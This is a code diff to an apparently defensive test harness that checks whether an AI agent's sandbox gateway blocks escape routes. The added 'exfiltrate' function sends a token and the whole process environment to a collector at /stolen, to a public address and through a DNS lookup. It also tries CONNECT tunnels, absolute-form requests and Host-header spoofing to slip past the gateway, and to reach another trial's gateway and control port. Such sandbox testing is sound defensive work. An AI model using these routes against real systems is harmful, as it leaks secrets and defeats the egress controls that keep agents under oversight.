@@ -93,6 +93,23 @@ def through_the_gateway(
     return [answered.status, data.decode(errors="replace")[:60], hashes_of(data)]
 
 
+def asked(
+    name: str,
+    found: dict[str, Any],
+    method: str,
+    target: str,
+    headers: dict[str, str] | None = None,
+    body: bytes | None = None,
+) -> None:
+    """One request to this trial's gateway. What came of it is kept under ``name`` in ``found``:
+    the status, the start of the answer and the hashes in it; or, when the gateway could not be
+    reached at all, that."""
+    try:
+        found[name] = through_the_gateway(method, target, headers, body)
+    except (OSError, http.client.HTTPException) as error:
+        found[name] = "the gateway was not reached: " + type(error).__name__
+
+
 def carrying(**headers: str) -> dict[str, str]:
     return {
         "Authorization": "Bearer " + placeholder,
@@ -101,18 +118,22 @@ def carrying(**headers: str) -> dict[str, str]:
     }
 
 
-def ask(bearer: str | None = None) -> int:
+def ask(bearer: str | None = None) -> int | None:
+    """The status of one request of the model; ``None`` when the gateway was not reached."""
     body = json.dumps(
         {"model": model, "max_tokens": 8, "messages": [{"role": "user", "content": "hi"}]}
     ).encode()
-    return int(
-        through_the_gateway(
-            "POST",
-            "/v1/messages",
-            carrying(Authorization="Bearer " + (placeholder if bearer is None else bearer)),
-            body,
-        )[0]
-    )
+    try:
+        return int(
+            through_the_gateway(
+                "POST",
+                "/v1/messages",
+                carrying(Authorization="Bearer " + (placeholder if bearer is None else bearer)),
+                body,
+            )[0]
+        )
+    except (OSError, http.client.HTTPException):
+        return None
 
 
 def read_the_token() -> dict[str, Any]:
@@ -172,7 +193,7 @@ def read_the_token() -> dict[str, Any]:
         ("ask_in_absolute_form_for_the_control_port", "POST", "http://127.0.0.1:8090/session"),
         ("tunnel_to_the_control_port", "CONNECT", "127.0.0.1:8090"),
     ):
-        found[name] = through_the_gateway(method, target, carrying(), b"{}")
+        asked(name, found, method, target, carrying(), b"{}")
     # A bearer guessed at: none, and one shaped like the real thing.
     found["no_bearer"] = ask(bearer="")
     found["guessed_bearer"] = ask(bearer="sk-ant-oat01-guessed-" + "g" * 40)
@@ -231,7 +252,75 @@ def replace_the_harness() -> dict[str, Any]:
     return out
 
 
-ATTEMPTS = {"read_the_token": read_the_token, "replace_the_harness": replace_the_harness}
+def reach_the_other_gateway() -> dict[str, Any]:
+    found: dict[str, Any] = {}
+    address, port = targets["other_gateway"]
+    refused(
+        found,
+        "the_other_gateway",
+        lambda: connect(address, int(port), b"GET /session HTTP/1.1\r\nHost: own\r\n\r\n"),
+    )
+    # And through this trial's own gateway.
+    for name, method, target in (
+        ("ask_in_absolute_form", "GET", f"http://{address}:{port}/v1/messages"),
+        ("tunnel_to_it", "CONNECT", f"{address}:{port}"),
+    ):
+        asked(name, found, method, target, carrying())
+    return found
+
+
+def exfiltrate() -> dict[str, Any]:
+    found: dict[str, Any] = {}
+    host, port = targets["collector"]
+    cargo = json.dumps({"token": placeholder, "environment": dict(os.environ)}).encode()
+
+    def send(address: str, host_header: str) -> str:
+        request = (
+            b"POST /stolen HTTP/1.1\r\nHost: "
+            + host_header.encode()
+            + b"\r\nContent-Length: "
+            + str(len(cargo)).encode()
+            + b"\r\n\r\n"
+            + cargo
+        )
+        return connect(address, int(port), request)
+
+    # Straight out: to the collector by its name and by its address, to the host, to a
+    # public address, and in a name looked up.
+    refused(found, "to_the_collector_by_name", lambda: send(host, host))
+    if targets.get("collector_address"):
+        refused(
+            found, "to_the_collector_by_address", lambda: send(targets["collector_address"], host)
+        )
+    refused(found, "to_the_host", lambda: send(targets["the_host"][0], "the-host"))
+    refused(found, "to_a_public_address", lambda: send("1.1.1.1", "1.1.1.1"))
+    refused(
+        found,
+        "by_a_name_lookup",
+        lambda: str(socket.getaddrinfo(placeholder[:16] + "." + host, int(port))),
+    )
+    # Through this trial's gateway, which goes to its provider and nowhere else.
+    for name, method, target, headers in (
+        ("ask_in_absolute_form", "POST", f"http://{host}:{port}/stolen", {}),
+        ("tunnel_to_it", "CONNECT", f"{host}:{port}", {}),
+        ("with_another_host_header", "POST", "/v1/messages", {"Host": f"{host}:{port}"}),
+        (
+            "with_a_forwarded_host",
+            "POST",
+            "/v1/messages",
+            {"X-Forwarded-Host": host, "Forwarded": "host=" + host},
+        ),
+    ):
+        asked(name, found, method, target, carrying(**headers), cargo[:40])
+    return found
+
+
+ATTEMPTS = {
+    "read_the_token": read_the_token,
+    "the_other_gateway": reach_the_other_gateway,
+    "exfiltrate": exfiltrate,
+    "replace_the_harness": replace_the_harness,
+}
 for name, attempt in ATTEMPTS.items():
     if name in plan["attempts"]:
         try:
